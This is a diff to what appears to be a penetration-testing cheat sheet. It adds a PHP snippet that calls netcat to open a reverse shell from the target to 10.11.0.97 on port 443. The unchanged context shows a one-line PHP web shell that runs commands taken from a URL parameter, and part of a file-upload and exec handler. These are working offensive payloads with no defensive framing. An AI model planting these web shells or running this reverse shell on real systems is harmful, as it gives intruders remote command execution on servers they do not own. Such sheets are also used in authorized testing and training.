@@ -173,7 +173,14 @@ find / -writable -type d 2>/dev/null
 ## PHP Web Shell
 ```php
 <?php echo shell_exec($_GET['cmd']); ?>
-
+```
+```php
+<?php
+$output = shell_exec('nc.exe 10.11.0.97 443 -e cmd.exe');
+echo "<pre>$output</pre>";
+?>
+```
+```php
 # Windows version, can be used by referencing $phpCode variable
 # File upload
 $phpCode = <<< 'EOD'
@@ -187,7 +194,6 @@ if (isset($_REQUEST['fexec'])) {
 };
 ?>
 EOD;
-
 ```
 
 ## Reverse Shells
